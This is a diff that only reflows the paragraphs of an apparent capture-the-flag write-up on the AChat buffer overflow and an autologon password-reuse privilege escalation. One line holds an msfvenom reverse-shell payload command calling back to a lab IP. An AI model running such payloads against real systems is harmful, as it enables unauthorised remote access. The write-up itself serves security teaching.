@@ -50,9 +50,13 @@ Those two port numbers are a fingerprint. Cross-reference them and they belong t
 
 AChat has a famous flaw, an SEH-based stack buffer overflow, written up on Exploit-DB as entry 36025 against version 0.150 beta7. Here is the plain version of what goes wrong.
 
-When a program takes a message, it sets aside a small box of memory to hold it, and right next to that box it keeps a sticky note saying where to return when the work is done. The program never checks whether your message fits the box. Send one longer than the box and the overflow writes past the edge, straight over the sticky note, and now you own the return address. Think of it like a valet stand with numbered hooks for keys and a clipboard at the end telling the valet which car to bring around next. Write a name too long for your hook and the letters spill onto the clipboard. The valet reads the clipboard, not your hook, and fetches whatever you scribbled there. You do not pick the lock. You rewrite the instruction the program trusts about where to go next.
+When a program takes a message, it sets aside a small box of memory to hold it, and right next to that box it keeps a sticky note saying where to return when the work is done. The program never checks whether your message fits the box. Send one longer than the box and the overflow writes past the edge, straight over the sticky note, and now you own the return address.
 
-The exploit on disk needs love before it will fire, and this is the part that makes Chatterbox a real exercise rather than a copy-paste. Three constraints box you in. The payload travels to UDP 9256, the character set is brutal because nulls and the entire high range `\x80` through `\xff` are forbidden, and you get only about 1152 bytes of room to work with. A normal reverse-shell payload is too fat and too full of illegal bytes to survive that. So you encode it to fit the rules, asking msfvenom for a unicode-safe encoder and telling it which register points at the buffer.
+Think of it like a valet stand with numbered hooks for keys and a clipboard at the end telling the valet which car to bring around next. Write a name too long for your hook and the letters spill onto the clipboard. The valet reads the clipboard, not your hook, and fetches whatever you scribbled there. You do not pick the lock. You rewrite the instruction the program trusts about where to go next.
+
+The exploit on disk needs love before it will fire, and this is the part that makes Chatterbox a real exercise rather than a copy-paste. Three constraints box you in. The payload travels to UDP 9256, the character set is brutal because nulls and the entire high range `\x80` through `\xff` are forbidden, and you get only about 1152 bytes of room to work with.
+
+A normal reverse-shell payload is too fat and too full of illegal bytes to survive that. So you encode it to fit the rules, asking msfvenom for a unicode-safe encoder and telling it which register points at the buffer.
 
 ```
 # msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.4 LPORT=443 \
@@ -131,9 +135,13 @@ That path never makes you Administrator. It only gets the one flag. The password
 
 It is easy to read Chatterbox as a museum piece. AChat is dead, the exploit is a decade old, nobody fires version 0.150 beta7 at a network on purpose. All true, and all beside the point, because the box stacks two lessons and only the bottom one is dated.
 
-The buffer overflow is the old half. The bug class is not new, the fix is well understood, and modern compilers and operating systems fight memory corruption hard now. Fine. But the privesc is the half that still ships green in 2026. There was no vulnerability in the climb to Administrator. Autologon is a documented, supported feature working exactly as designed, writing a cleartext password to a registry key that any local user can read. Nobody misconfigured it. The exposure is baked in. Stack that on top of one password reused across two accounts and the entire second half of the box is two ordinary decisions, made for convenience, that happened to line up into a free win.
+The buffer overflow is the old half. The bug class is not new, the fix is well understood, and modern compilers and operating systems fight memory corruption hard now. Fine. But the privesc is the half that still ships green in 2026. There was no vulnerability in the climb to Administrator.
 
-That is the part to carry out of the lab. You cannot patch your way out of a secret stored in plain text by a feature that has to store it in plain text to function, and you cannot patch your way out of a human using the same password twice. A scanner will flag the ancient chat program in a heartbeat. It will say nothing about the autologon key, because nothing is broken there. The thing quietly holding the door open is not a CVE. It is a convenience that requires a secret, and a person who only had one secret to give.
+Autologon is a documented, supported feature working exactly as designed, writing a cleartext password to a registry key that any local user can read. Nobody misconfigured it. The exposure is baked in. Stack that on top of one password reused across two accounts and the entire second half of the box is two ordinary decisions, made for convenience, that happened to line up into a free win.
+
+That is the part to carry out of the lab. You cannot patch your way out of a secret stored in plain text by a feature that has to store it in plain text to function, and you cannot patch your way out of a human using the same password twice.
+
+A scanner will flag the ancient chat program in a heartbeat. It will say nothing about the autologon key, because nothing is broken there. The thing quietly holding the door open is not a CVE. It is a convenience that requires a secret, and a person who only had one secret to give.
 
 ## 0x06 · outro
 
